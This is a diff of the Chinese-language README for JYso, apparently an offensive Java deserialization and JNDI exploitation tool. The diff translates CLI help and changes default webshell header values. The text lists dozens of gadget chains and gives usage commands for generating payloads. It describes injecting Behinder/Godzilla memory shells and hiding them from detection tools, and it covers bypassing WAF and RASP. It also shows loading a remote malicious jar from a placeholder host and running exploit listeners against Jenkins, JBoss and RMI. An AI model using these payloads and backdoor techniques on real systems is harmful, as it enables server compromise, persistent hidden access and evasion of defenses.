@@ -573,178 +573,106 @@ jndi:ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/all:xxxxxx.dns.
 [root]#~  Available payload types:
      Payload                                     Authors                                Dependencies                                                                                                                                                                        
      -------                                     -------                                ------------                                                                                                                                                                        
-     AspectJWeaver                               @Jang                                  aspectjweaver:1.9.2, commons-collections:3.2.2    
-                                                                                                                                       
-     AspectJWeaver2                                                                     aspectjweaver:1.9.2, commons-collections:3.2.2    
-                                                                                                                                       
-     BeanShell1                                  @pwntester, @cschneider4711            bsh:2.0b5                        
-                                                                                                                                                        
-     C3P0                                        @mbechler                              c3p0:0.9.5.2, mchange-commons-java:0.2.11      
-                                                                                                                                          
-     C3P02                                                                              c3p0:0.9.5.2, mchange-commons-java:0.2.11, tomcat:8.5.35  
-                                                                                                                
+     AspectJWeaver                               @Jang                                  aspectjweaver:1.9.2, commons-collections:3.2.2                                                                                                                                
+     AspectJWeaver2                                                                     aspectjweaver:1.9.2, commons-collections:3.2.2                                                                                                                                    
+     BeanShell1                                  @pwntester, @cschneider4711            bsh:2.0b5                                                                                                                                                                         
+     C3P0                                        @mbechler                              c3p0:0.9.5.2, mchange-commons-java:0.2.11                                                                                                                                          
+     C3P02                                                                              c3p0:0.9.5.2, mchange-commons-java:0.2.11, tomcat:8.5.35                                                                                                           
      C3P03                                                                              c3p0:0.9.5.2, mchange-commons-java:0.2.11, tomcat:8.5.35, groovy:2.3.9                                                                                                              
-
      C3P04                                                                              c3p0:0.9.5.2, mchange-commons-java:0.2.11, tomcat:8.5.35, snakeyaml:1.30                                                                                                            
-
      C3P092                                      @mbechler                              c3p0:0.9.2-pre2-RELEASE ~ 0.9.5-pre8, mchange-commons-java:0.2.11                                                                                                                   
-
      Click1                                      @artsploit                             click-nodeps:2.3.0, javax.servlet-api:3.1.0                                                                                                                                         
-
      Clojure                                     @JackOfMostTrades                      clojure:1.8.0                                                                                                                                                                       
-
      CommonsBeanutils1                           @frohoff                               commons-beanutils:1.9.2, commons-collections:3.1, commons-logging:1.2                                                                                                               
-
      CommonsBeanutils1183NOCC                                                           commons-beanutils:1.8.3                                                                                                                                                             
-
      CommonsBeanutils1Jdbc                       @frohoff                               commons-beanutils:1.9.2, commons-collections:3.1, commons-logging:1.2                                                                                                               
-
      CommonsBeanutils2                                                                  commons-beanutils:1.9.2                                                                                                                                                             
-
      CommonsBeanutils2Jdbc                       @frohoff                               commons-beanutils:1.9.2                                                                                                                                                             
-
      CommonsBeanutils2NOCC                                                              commons-beanutils:1.8.3, commons-logging:1.2                                                                                                                                        
-
      CommonsBeanutilsAttrCompare                 @水滴                                   commons-beanutils:1.9.2                                                                                                                                                           
-
      CommonsBeanutilsAttrCompare183              @SummerSec                             commons-beanutils:1.8.3                                                                                                                                                             
-
      CommonsBeanutilsObjectToStringComparator    @水滴                                   commons-beanutils:1.9.2, commons-lang3:3.10                                                                                                                                       
-
      CommonsBeanutilsObjectToStringComparator183 @SummerSec                             commons-beanutils:1.8.3, commons-lang3:3.10                                                                                                                                         
-
      CommonsBeanutilsPropertySource              @SummerSec                             commons-beanutils:1.9.2, log4j-core:2.17.1                                                                                                                                          
-
      CommonsBeanutilsPropertySource183           @SummerSec                             commons-beanutils:1.9.2, log4j-core:2.17.1                                                                                                                                          
-
      CommonsCollections1                         @frohoff                               commons-collections:3.1                                                                                                                                                             
-
      CommonsCollections10                                                               commons-collections:3.2.1                                                                                                                                                           
-
      CommonsCollections11                                                                                                                                                                                                                                                   
-
      CommonsCollections12                                                               commons-collections:3.2.1                                                                                                                                                           
-
      CommonsCollections2                         @frohoff                               commons-collections4:4.0                                                                                                                                                            
-
      CommonsCollections3                         @frohoff                               commons-collections:3.1                                                                                                                                                             
-
      CommonsCollections4                         @frohoff                               commons-collections4:4.0                                                                                                                                                            
-
      CommonsCollections5                         @matthias_kaiser, @jasinner            commons-collections:3.1                                                                                                                                                             
-
      CommonsCollections6                         @matthias_kaiser                       commons-collections:3.1                                                                                                                                                             
-
      CommonsCollections7                         @scristalli, @hanyrax, @EdoardoVignati commons-collections:3.1                                                                                                                                                             
-
      CommonsCollections8                         @navalorenzo                           commons-collections4:4.0                                                                                                                                                            
-
      CommonsCollections9                         @梅子酒                                 commons-collections:3.2.1                                                                                                                                                        
-
      CommonsCollectionsK1                                                               commons-collections:3.1                                                                                                                                                             
-
      CommonsCollectionsK1Jdbc                                                                                                                                                                                                                                               
-
      CommonsCollectionsK2                                                               commons-collections:4.0                                                                                                                                                             
-
      CommonsCollectionsK3                        @matthias_kaiser                       commons-collections:3.1                                                                                                                                                             
-
      CommonsCollectionsK4                        @matthias_kaiser                       commons-collections:4.0                                                                                                                                                             
-
      CommonsCollectionsK5                                                               commons-collections:4.0                                                                                                                                                             
-
      CommonsCollectionsK6                                                               commons-collections:4.0                                                                                                                                                             
-
      Fastjson1                                                                                                                                                                                                                                                              
-
      Fastjson2                                                                                                                                                                                                                                                              
-
      Groovy1                                     @frohoff                               groovy:2.3.9                                                                                                                                                                        
-
      Hibernate1                                  @mbechler                              hibernate-core:4.3.11.Final, aopalliance:1.0, jboss-logging:3.3.0.Final, javax.transaction-api:1.2, dom4j:1.6.1                                                                     
-
      Hibernate2                                  @mbechler                              hibernate-core:4.3.11.Final, aopalliance:1.0, jboss-logging:3.3.0.Final, javax.transaction-api:1.2, dom4j:1.6.1                                                                     
-
      JBossInterceptors1                          @matthias_kaiser                       javassist:3.12.1.GA, jboss-interceptor-core:2.0.0.Final, cdi-api:1.0-SP1, javax.interceptor-api:3.1, jboss-interceptor-spi:2.0.0.Final, slf4j-api:1.7.21                            
-
      JRE8u20                                     @frohoff                                                                                                                                                                                                                   
-
      JRE8u20_2                                                                                                                                                                                                                                                              
-
      JRMPClient                                  @mbechler                                                                                                                                                                                                                  
-
      JRMPClient_Activator                        @mbechler                                                                                                                                                                                                                  
-
      JRMPClient_Obj                              @mbechler                                                                                                                                                                                                                  
-
      JRMPListener                                @mbechler                                                                                                                                                                                                                  
-
      JSON1                                       @mbechler                              json-lib:jar:jdk15:2.4, spring-aop:4.1.4.RELEASE, aopalliance:1.0, commons-logging:1.2, commons-lang:2.6, ezmorph:1.0.6, commons-beanutils:1.9.2, spring-core:4.1.4.RELEASE, commons-collections:3.1
      Jackson                                                                                                                                                                                                                                                                
-
      JacksonLdapAttr                                                                                                                                                                                                                                                        
-
      JavassistWeld1                              @matthias_kaiser                       javassist:3.12.1.GA, weld-core:1.1.33.Final, cdi-api:1.0-SP1, javax.interceptor-api:3.1, jboss-interceptor-spi:2.0.0.Final, slf4j-api:1.7.21                                        
-
      Jdk7u21                                     @frohoff                                                                                                                                                                                                                   
-
      Jdk7u21variant                              @potats0                                                                                                                                                                                                                   
-
      Jython1                                     @pwntester, @cschneider4711            jython-standalone:2.5.2                                                                                                                                                             
-
      MozillaRhino1                               @matthias_kaiser                       js:1.7R2                                                                                                                                                                            
-
      MozillaRhino2                               @_tint0                                js:1.7R2                                                                                                                                                                            
-
      Myfaces1                                    @mbechler                                                                                                                                                                                                                  
-
      Myfaces2                                                                                                                                                                                                                                                               
-
      ROME                                        @mbechler                              rome:1.0                                                                                                                                                                            
-
      ROME2                                                                              rome:1.0                                                                                                                                                                            
-
      RenderedImage                                                                      jai-codec-1.1.3                                                                                                                                                                     
-
      SignedObject                                                                                                                                                                                                                                                           
-
      Spring1                                     @frohoff                               spring-core:4.1.4.RELEASE, spring-beans:4.1.4.RELEASE                                                                                                                               
-
      Spring2                                     @mbechler                              spring-core:4.1.4.RELEASE, spring-aop:4.1.4.RELEASE, aopalliance:1.0, commons-logging:1.2                                                                                           
-
      Spring3                                                                            spring-tx:5.2.3.RELEASE, spring-context:5.2.3.RELEASE, javax.transaction-api:1.2                                                                                                    
-
      URLDNS                                      @gebl                                                                                                                                                                                                                      
-
      Vaadin1                                     @kai_ullrich                           vaadin-server:7.7.14, vaadin-shared:7.7.14                                                                                                                                          
-
      Wicket1                                     @jacob-baines                          wicket-util:6.23.0, slf4j-api:1.6.4                                                                                                                                                 
 
 
 
 usage: JYso-[version].jar [-ch <arg>] [-dcfp <arg>] [-dl <arg>] [-dt <arg>] [-f <arg>] [-g <arg>] [-gen] [-gzk <arg>] [-h] [-hk <arg>] [-ht <arg>] [-hv <arg>] [-i] [-mcl] [-n <arg>] [-ncs] [-o] [-p
        <arg>] [-pw <arg>] [-rh] [-u <arg>] [-yso <arg>]
- -ch,--cmd-header <arg>                      Request Header which pass the command to Execute,default [X-Token-Data]
- -dcfp,--define-class-from-parameter <arg>   Customize parameter name when using DefineClassFromParameter
- -dl,--dirty-length <arg>                    Length of dirty data when using type 1 or 3/Counts of Nesting loops when using type 2
- -dt,--dirty-type <arg>                      Using dirty data to bypass WAF，type: 1:Random Hashable Collections/2:LinkedList Nesting/3:TC_RESET in Serialized Data
- -f,--file <arg>                             Write Output into FileOutputStream (Specified FileName)
+ -ch,--cmd-header <arg>                      请求头，将命令传递给执行，默认[X-Token-Data]
+ -dcfp,--define-class-from-parameter <arg>   使用 DefineClassFromParameter 时自定义参数名称
+ -dl,--dirty-length <arg>                    使用类型 1 或 3 时的脏数据长度/使用类型 2 时的嵌套循环计数
+ -dt,--dirty-type <arg>                      利用脏数据绕过WAF，类型：1:Random Hashable Collections/2:LinkedList Nesting/3:Serialized Data中的TC_RESET
+ -f,--file <arg>                             将输出写入 FileOutputStream（指定文件名）
  -g,--gadget <arg>                           Java deserialization gadget
- -gen,--gen-mem-shell                        Write Memory Shell Class to File
+ -gen,--gen-mem-shell                        将内存 Shell 类写入文件
  -gzk,--godzilla-key <arg>                   Godzilla key,default [key]
- -h,--hide-mem-shell                         Hide memory shell from detection tools (type 2 only support SpringControllerMS)
- -hk,--header-key <arg>                      MemoryShell Header Check,Request Header Key,default [Referer]
- -ht,--hide-type <arg>                       Hide memory shell,type 1:write /jre/lib/charsets.jar 2:write /jre/classes/
- -hv,--header-value <arg>                    MemoryShell Header Check,Request Header Value,default [https://nu1r.cn/]
- -i,--inherit                                Make payload inherit AbstractTranslet or not (Lower JDK like 1.6 should inherit)
- -mcl,--mozilla-class-loader                 Using org.mozilla.javascript.DefiningClassLoader in TransformerUtil
- -n,--gen-mem-shell-name <arg>               Memory Shell Class File Name
- -ncs,--no-com-sun                           Force Using org.apache.XXX.TemplatesImpl instead of com.sun.org.apache.XXX.TemplatesImpl
- -o,--obscure                                Using reflection to bypass RASP
+ -h,--hide-mem-shell                         对检测工具隐藏内存外壳（类型2仅支持SpringControllerMS）
+ -hk,--header-key <arg>                      MemoryShell 标头检查，请求标头密钥，默认 [Referer]
+ -ht,--hide-type <arg>                       隐藏内存shell，输入1：write /jre/lib/charsets.jar 2：write /jre/classes/
+ -hv,--header-value <arg>                    MemoryShell 标头检查,请求标头值,默认 [https://QI4L.cn/]
+ -i,--inherit                                是否让payload继承AbstractTranslet（低版本的JDK如1.6应该继承）
+ -mcl,--mozilla-class-loader                 在 TransformerUtil 中使用 org.mozilla.javascript.DefiningClassLoader
+ -n,--gen-mem-shell-name <arg>               内存外壳类文件名
+ -ncs,--no-com-sun                           强制使用 org.apache.XXX.TemplatesImpl 而不是 com.sun.org.apache.XXX.TemplatesImpl
+ -o,--obscure                                使用反射绕过RASP
  -p,--parameters <arg>                       Gadget parameters
- -pw,--password <arg>                        Behinder or Godzilla password,default [p@ssw0rd]
- -rh,--rhino                                 ScriptEngineManager Using Rhino Engine to eval JS
- -u,--url <arg>                              MemoryShell binding url pattern,default [/version.txt]
+ -pw,--password <arg>                        Behinder 或 Godzilla 密码，默认 [p@ssw0rd]
+ -rh,--rhino                                 使用Rhino Engine 把内存马代码转换为JS
+ -u,--url <arg>                              MemoryShell绑定url模式，默认[/QI4L]
  -yso,--ysoserial <arg>                      Java deserialization
 
 
@@ -843,26 +771,22 @@ java -jar JYso-[version].jar -yso 1 -g [payload] -p '[command]' -i -f evil.ser
 - CommonsCollections1
 - CommonsCollections5
 - CommonsCollections6
+- CommonsCollections7
+- CommonsCollections9
 - CommonsCollectionsK3
 - CommonsCollectionsK4
-- CommonsCollections7
 - commonscollectionsK5
-- CommonsCollections9
 
 本项目为其拓展了除了 Runtime 执行命令意外的多种利用方式，具体如下：
 
 - TS ：Thread Sleep - 通过 `Thread.sleep()` 的方式来检查是否存在反序列化漏洞，使用命令：`TS-10`
-- RC ：Remote Call - 通过 `URLClassLoader.loadClass()`
-  来调用远程恶意类并初始化，使用命令：`RC-http://xxxx.com/evil.jar#EvilClass`
+- RC ：Remote Call - 通过 `URLClassLoader.loadClass()` 来调用远程恶意类并初始化，使用命令：`RC-http://xxxx.com/evil.jar#EvilClass`
 - WF ：Write File - 通过 `FileOutputStream.write()` 来写入文件，使用命令：`WF-/tmp/shell#d2hvYW1p`
-- PB ：ProcessBuilder 通过 `ProcessBuilder.start()` 来执行系统命令，使用命令 `PB-lin-d2hvYW1p` / `PB-win-d2hvYW1p`
-  分别在不同操作系统执行命令
-- SE ：ScriptEngine - 通过 `ScriptEngineManager.getEngineByName('js').eval()` 来解析 JS 代码调用 Runtime
-  执行命令，使用命令 `SE-d2hvYW1`
+- PB ：ProcessBuilder 通过 `ProcessBuilder.start()` 来执行系统命令，使用命令 `PB-lin-d2hvYW1p` / `PB-win-d2hvYW1p`分别在不同操作系统执行命令
+- SE ：ScriptEngine - 通过 `ScriptEngineManager.getEngineByName('js').eval()` 来解析 JS 代码调用 Runtime 执行命令，使用命令 `SE-d2hvYW1`
 - DL ：DNS LOG - 通过 `InetAddress.getAllByName()` 来触发 DNS 解析，使用命令 `DL-xxxdnslog.cn`
 - HL ：HTTP LOG - 通过 `URL.getContent()` 来触发 HTTP LOG，使用命令 `HL-http://xxx.com`
-- BC ：BCEL Classloader - 通过 `..bcel...ClassLoader.loadClass().newInstance()` 来加载 BCEL
-  类字节码，使用命令 `BC-$BCEL$xxx`，也可以使用 `BC-EX-TomcatEcho` 或 `BC-LF-/tmp/aaa.class` 来执行高级功能
+- BC ：BCEL Classloader - 通过 `..bcel...ClassLoader.loadClass().newInstance()` 来加载 BCEL 类字节码，使用命令 `BC-$BCEL$xxx`，也可以使用 `BC-EX-TomcatEcho` 或 `BC-LF-/tmp/aaa.class` 来执行高级功能
 - JD ：JNDI Lookup - 通过 `InitialContext.lookup()` 来触发 JNDI 注入，使用命令 `JD-ldap://xxx/xx`
 - 其他：普通命令执行 - 通过 `Runtime.getRuntime().exec()` 执行系统命令，使用命令 `whoami`
 
@@ -994,8 +918,8 @@ java -jar JYso-[version].jar -yso 1 -g URLDNS -p 'all:xxxxxx.dns.log'
 
 ### 2.5.1 命令执行及后门类
 
-对于植入的内存马及恶意逻辑，首先为了隐藏内存马，通过逻辑进行了判断，需要在请求 Header 中添加 `Referer: https://su18.org/ `，其次执行不同的逻辑：
-这个校验的 header 头部和值可以通过 `-hk "Referer" -hv "https://su18.org/"` 来进行自定义指定。
+对于植入的内存马及恶意逻辑，首先为了隐藏内存马，通过逻辑进行了判断，需要在请求 Header 中添加 `Referer: https://QI4L.cn/ `，其次执行不同的逻辑：
+这个校验的 header 头部和值可以通过 `-hk "Referer" -hv "https://QI4L.cn/"` 来进行自定义指定。
 
 1. 如果是 <font color="orange">CMD</font> 内存马，程序会从 `X-Token-Data` 中读取待执行的命令，并将执行结果进行回显，这个头部可以通过 `-ch "testecho"` 来指定。
 
@@ -1027,8 +951,6 @@ java -jar JYso-[version].jar -yso 1 -g URLDNS -p 'all:xxxxxx.dns.log'
 是在目标服务器上的指定端口启动注册中心（如果没有），并向其中绑定恶意的后门类，配合 `exploit.org.qi.ysuserial.RMIBindExploit`
 进行命令执行
 
-![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdowniShot_2022-08-12_18.19.48.png)
-
 ## 2.6 防御的绕过
 
 这部分不涉及使用方式，只是简单的描述一下项目中所使用的绕过方式供大家了解。
@@ -1056,3 +978,22 @@ java -jar JYso-[version].jar -yso 1 -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThre
 的防御，具体的技术实现就不细说了，感兴趣的朋友可以反编译 jar 包查看相关代码。 可以使用 -o 参数指定使用绕过 RASP 的相关技术。
 
 目前已支持动态生成混淆的类名，不存在任何 `qi4l` 关键字。
+
+## 2.9 Exploit
+
+除了单独的参数外，其余参数与 payload 的参数保持一致
+
+- JBoss.java
+- JenkinsCLI.java
+- JenkinsListener
+- JenkinsReverse
+- JMXInvokeMBean
+- JRMPClassLoadingListener
+- JRMPClient
+- JRMPListener
+- JSF
+- RMIBindExploit
+
+```
+java -cp JYso-[version].jar -yso 1 com.qi4l.jndi.exploit.JRMPListener 8888 -g CommonsCollections1 -p whoami
+```
